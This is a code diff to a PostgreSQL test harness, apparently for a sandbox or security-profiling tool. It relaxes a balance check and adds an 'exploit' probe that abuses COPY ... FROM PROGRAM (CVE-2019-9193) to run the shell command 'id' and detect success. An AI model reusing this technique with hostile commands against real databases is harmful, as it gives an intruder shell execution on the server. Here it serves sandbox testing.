@@ -93,7 +93,9 @@ def train(port, iterations):
         key = i % 1000 + 1
         rows = query(port, f"BEGIN; UPDATE bench_accounts SET balance=balance+1 WHERE id={key}; "
                      f"SELECT balance FROM bench_accounts WHERE id={key}; COMMIT;")
-        require(rows, [(str(i // 1000 + 1),)])
+        # At least: repeated train calls (kubescape_record.py) keep incrementing the same rows.
+        if len(rows) != 1 or int(rows[0][0]) < i // 1000 + 1:
+            raise RuntimeError(f"unexpected PostgreSQL balance {rows!r}")
 
 
 def rollback(port):
@@ -151,3 +153,17 @@ def dump_restore(port):
 
 
 TESTS = [rollback, vacuum_checkpoint, dump_restore]
+
+
+def copy_from_program(port):
+    """CVE-2019-9193 (disputed, superuser feature): COPY ... FROM PROGRAM runs a shell command."""
+    try:
+        rows = query(port, "CREATE TEMP TABLE sandsmith_rce(line text); "
+                           "COPY sandsmith_rce FROM PROGRAM 'id'; SELECT line FROM sandsmith_rce;")
+    except RuntimeError as exc:
+        return False, f"error: {exc}"
+    text = " ".join(row[0] for row in rows if row and row[0])
+    return "uid=" in text, f"rows: {text[:60]}"
+
+
+EXPLOITS = [copy_from_program]
